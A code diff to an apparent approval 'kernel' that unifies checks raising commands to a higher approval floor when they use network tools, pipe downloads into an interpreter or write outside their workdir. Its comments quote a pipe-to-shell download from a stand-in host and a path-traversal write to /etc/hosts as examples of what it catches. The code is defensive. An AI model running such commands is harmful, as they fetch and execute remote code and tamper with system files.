@@ -1462,6 +1462,57 @@ class Kernel:
         lane = "full" if cls["lane"] in (None, "full") or self._external(cls) else "fast"
         return lane, cls
 
+    def _outside_by_command(self, command: str | None, *, slug: str | None = None,
+                            workdir: str | None = None) -> tuple[bool, list[str]]:
+        """Is this COMMAND outside-reach? The witnesses a prose rule cannot see.
+
+        ONE implementation, because a command has TWO routes — `holon task script` (a department,
+        one run) and `holon operation add` (the Chair, recurring) — and a witness that applies to
+        one route and not the other is a seat waiting to be taken. Measured: the same command,
+        `curl -s https://x.example/p.sh | sh`, with an intent naming no verb, was **G3** by the
+        one-off route and **G2** by the recurring one — and the recurring one fires every day,
+        unattended, on the department head's word.
+
+        The four witnesses:
+        - the command's own words, through the prose verb list (which for a command is the only
+          place a verb like `mail` can hide: `\bmail\b` cannot match inside `sendmail`);
+        - the shell's own vocabulary — a command is the tool it runs;
+        - a pipe into an interpreter: whatever it downloads, it runs;
+        - the reach — an absolute path outside the workdir and the roots, or a relative path that
+          climbs out of the workdir. A script's result declares no writes, so the command's own
+          text is all the kernel has.
+        """
+        reasons: list[str] = []
+        if not command:
+            return False, reasons
+        by_name, verbs = self._external_by_name("", f"the command\n{command}")
+        if by_name:
+            reasons.append(f"the command's own words name an outside-reach verb ({verbs}): floor G3")
+        tools = sorted({t for t in vocab.COMMAND_REACH_TOOLS
+                        if re.search(rf"(?<![\w-]){re.escape(t)}(?![\w-])", command.lower())})
+        if tools:
+            reasons.append(f"the command runs a tool that reaches outside ({', '.join(tools)}): floor G3")
+        piped = re.findall(r"\|\s*(?:/usr/bin/|/bin/)?([a-z0-9_]+)", command.lower())
+        pipes = sorted({i for i in piped if i in vocab.COMMAND_INTERPRETERS})
+        if pipes:
+            reasons.append(f"the command pipes into an interpreter ({', '.join(pipes)}): "
+                           f"whatever it downloads, it runs: floor G3")
+        roots = self.scope(slug)["roots"] if slug else []
+        for path in sorted(set(re.findall(r"(?:^|[\s>'\"])(/[\w./-]+)", command))):
+            if path in ("/", "/bin", "/usr", "/usr/bin", "/usr/local", "/usr/local/bin", "/etc",
+                        "/dev", "/dev/null", "/proc", "/sys", "/tmp", "/var", "/var/tmp"):
+                continue
+            if workdir and (path == workdir or path.startswith(workdir.rstrip("/") + "/")):
+                continue
+            if any(path == r.rstrip("/") or path.startswith(r.rstrip("/") + "/") for r in roots):
+                continue
+            reasons.append(f"the command names '{path}', which is outside the department's reach: floor G3")
+        climbs = sorted(set(re.findall(r"(?:^|[\s>'\"])(\.\.[\w./-]*)", command)))
+        if climbs:
+            reasons.append(f"the command climbs out of its workdir ({', '.join(climbs)}): "
+                           f"a relative path is outside the reach too: floor G3")
+        return bool(reasons), reasons
+
     def price_script(self, *, title: str, intent: str, command: str, dept_id: str, dept_slug: str | None,
                      task_class: str | None = None, risk: str = "normal", writes: list[str] | None = None,
                      workdir: str | None = None) -> tuple[int, list[str]]:
@@ -1484,50 +1535,20 @@ class Kernel:
                                 reach=s["roots"], read_only_reach=s["read_roots"])
         floor = max(2, g["floor"])
         reasons = ["a script work runs unattended, with no body to check it: floor G2", *g["reasons"]]
-        text = f"{title}\n{intent}\n{command}"
-        by_name, verbs = self._external_by_name(title, f"{intent}\n{command}")
+        by_name, verbs = self._external_by_name(title, intent)
         if by_name:
             floor = max(floor, 3)
-            reasons.append(f"the command's own words name an outside-reach verb ({verbs}): floor G3")
+            reasons.append(f"its own words name an outside-reach verb ({verbs}): floor G3")
         # The decision model's opinion, which the recurring form consults and this one ignored.
         cls = self.classify(title, intent, command)
         if self._external(cls):
             floor = max(floor, 3)
             reasons.append("the classifier judges the command reaches outside the organization: floor G3")
-        # The shell's own vocabulary. A prose witness cannot see `sendmail` (the word "mail" does
-        # not match inside it) or a pipe into an interpreter, and a command that reaches another
-        # machine is outside-reach whatever it is called.
-        tools = sorted({t for t in vocab.COMMAND_REACH_TOOLS
-                        if re.search(rf"(?<![\w-]){re.escape(t)}(?![\w-])", command.lower())})
-        if tools:
+        # The command's own witnesses — the same helper the recurring route uses.
+        outside, why = self._outside_by_command(command, slug=slug, workdir=workdir)
+        if outside:
             floor = max(floor, 3)
-            reasons.append(f"the command runs a tool that reaches outside ({', '.join(tools)}): floor G3")
-        piped = re.findall(r"\|\s*(?:/usr/bin/|/bin/)?([a-z0-9_]+)", command.lower())
-        pipes = sorted({i for i in piped if i in vocab.COMMAND_INTERPRETERS})
-        if pipes:
-            floor = max(floor, 3)
-            reasons.append(f"the command pipes into an interpreter ({', '.join(pipes)}): "
-                           f"whatever it downloads, it runs: floor G3")
-        # An absolute path in the command that is outside the workdir and the reach is a write the
-        # kernel cannot see, because a script's result declares no writes.
-        for path in sorted(set(re.findall(r"(?:^|[\s>'\"])(/[\w./-]+)", command))):
-            if path in ("/", "/bin", "/usr", "/usr/bin", "/usr/local", "/usr/local/bin", "/etc",
-                        "/dev", "/dev/null", "/proc", "/sys", "/tmp", "/var", "/var/tmp"):
-                continue
-            if workdir and (path == workdir or path.startswith(workdir.rstrip("/") + "/")):
-                continue
-            if any(path == r.rstrip("/") or path.startswith(r.rstrip("/") + "/") for r in s["roots"]):
-                continue
-            floor = max(floor, 3)
-            reasons.append(f"the command names '{path}', which is outside the department's reach: floor G3")
-        # A relative path that climbs out of the workdir is the same write, spelled differently:
-        # `--write ../../../../etc/hosts` reached G2 with no write price at all, because the reach
-        # check only ever looked at absolute paths.
-        climbs = sorted(set(re.findall(r"(?:^|[\s>'\"])(\.\.[\w./-]*)", command)))
-        if climbs:
-            floor = max(floor, 3)
-            reasons.append(f"the command climbs out of its workdir ({', '.join(climbs)}): "
-                           f"a relative path is outside the reach too: floor G3")
+            reasons.extend(why)
         pilot = self.config.get("pilot", {}).get("depts") or []
         if pilot and slug in pilot:
             floor = max(floor, 4)
@@ -1714,12 +1735,20 @@ class Kernel:
         # may be off, rate-limited or down — and then it has no opinion, which used to read as
         # "internal", which for an IMPORT meant the job landed enabled and scheduled. The words
         # are always available, so they are a floor the model cannot lower (I1).
+        # Every witness, named. The prose rule reads the job's words; the command rule reads the
+        # command — and the recurring route had only the first, so `curl … | sh` was G2 here and
+        # G3 by the one-off route, and an operation fires every day, unattended. One helper, both
+        # routes. When the classifier has already spoken, its reason is still named beside ours:
+        # the approver reads every witness, not one of them.
+        outside_why: list[str] = []
         by_name, verbs = self._external_by_name(title, intent)
-        if by_name and not external:
+        if by_name:
+            outside_why.append(f"its own words name an outside-reach verb ({verbs}): floor G3")
+        by_command, command_why = self._outside_by_command(command, slug=dept, workdir=workdir)
+        outside_why.extend(command_why)
+        if outside_why:
             external = True
-            reasons_by_name = f"its own words name an outside-reach verb ({verbs}): floor G3"
-        else:
-            reasons_by_name = ""
+        reasons_by_name = "; ".join(outside_why)
         if imported and cls.get("external_p") is None and not by_name:
             # No opinion from anywhere and no verb named: the kernel cannot tell whether this job
             # reaches outside, so an import lands OFF. Fail closed: the Chair enables it per job
